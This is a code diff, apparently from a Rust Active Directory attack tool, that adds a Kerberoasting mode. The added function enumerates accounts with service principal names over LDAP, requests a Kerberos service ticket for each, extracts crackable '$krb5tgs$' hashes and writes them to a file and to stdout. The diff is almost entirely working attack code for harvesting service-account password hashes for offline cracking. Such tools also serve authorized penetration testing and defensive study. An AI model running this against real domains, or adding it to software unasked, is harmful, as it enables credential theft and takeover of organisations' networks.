@@ -28,6 +28,12 @@ fn main() -> anyhow::Result<()> {
         .init();
 
     let cli = Cli::parse();
+
+    // Kerberoasting is a distinct mode: enumerate SPN accounts, roast them, write the hashes, done.
+    if cli.kerberoast {
+        return run_kerberoast(&cli);
+    }
+
     let started = now();
 
     let pool = rayon::ThreadPoolBuilder::new()
@@ -363,6 +369,75 @@ fn parse_aes_key(hex: &str) -> anyhow::Result<sm_krb::Key> {
         n => anyhow::bail!("--aes-key must be 32 hex (AES128) or 64 hex (AES256), got {n} bytes"),
     };
     sm_krb::Key::new(etype, bytes).map_err(|e| anyhow::anyhow!("invalid AES key: {e}"))
+}
+
+/// Kerberoast mode: LDAP-enumerate accounts with an SPN, request a service ticket for each with the
+/// Kerberos TGT, extract the crackable `$krb5tgs$` hash, and write them to `<output>/kerberoast.txt`
+/// (also echoed to stdout). Runs instead of the share scan.
+fn run_kerberoast(cli: &Cli) -> anyhow::Result<()> {
+    let dc = cli
+        .dc
+        .as_deref()
+        .or(cli.target.as_deref())
+        .filter(|d| !d.is_empty())
+        .ok_or_else(|| {
+            anyhow::anyhow!("--kerberoast requires --dc (the domain controller / KDC)")
+        })?;
+    let password = load_password(cli)?;
+
+    // The Kerberos TGT that mints each roast ticket (password / --ticket / --aes-key).
+    let kerb = build_kerberos_auth(cli, password.as_deref()).context("Kerberos authentication")?;
+
+    // Enumerate SPN-bearing user accounts over LDAP (same bind as computer discovery).
+    let accounts = discovery::ldap::discover_spn_accounts(
+        dc,
+        cli.domain.as_deref(),
+        cli.base_dn.as_deref(),
+        cli.username.as_deref(),
+        password.as_deref(),
+        discovery::ldap::LdapTls {
+            ldaps: cli.ldaps,
+            insecure: cli.ldap_insecure,
+        },
+    )
+    .context("LDAP SPN enumeration")?;
+    info!("kerberoast: {} account(s) with an SPN", accounts.len());
+
+    let realm = kerb.realm().to_string();
+    let mut hashes = Vec::new();
+    for acct in &accounts {
+        // One ticket per account suffices to crack its password; use its first SPN.
+        let spn = &acct.spns[0];
+        match kerb.ticket_for_spn(spn) {
+            Ok(st) => match sm_krb::krb5tgs_hash(&st.ticket, &acct.sam_account_name, &realm, spn) {
+                Ok(h) => {
+                    info!("roasted {} ({spn})", acct.sam_account_name);
+                    hashes.push(h);
+                }
+                Err(e) => warn!("{} ({spn}): hash extract: {e}", acct.sam_account_name),
+            },
+            Err(e) => warn!("{} ({spn}): {e}", acct.sam_account_name),
+        }
+    }
+
+    std::fs::create_dir_all(&cli.output)
+        .with_context(|| format!("creating {}", cli.output.display()))?;
+    let path = cli.output.join("kerberoast.txt");
+    let body = if hashes.is_empty() {
+        String::new()
+    } else {
+        format!("{}\n", hashes.join("\n"))
+    };
+    std::fs::write(&path, body).with_context(|| format!("writing {}", path.display()))?;
+    info!(
+        "kerberoast: wrote {} hash(es) to {}",
+        hashes.len(),
+        path.display()
+    );
+    for h in &hashes {
+        println!("{h}");
+    }
+    Ok(())
 }
 
 /// Parse the 16-byte NT/MD4 hash from `--nt-hash` (`LM:NT` or a bare 32-hex NT hash) for DPAPI
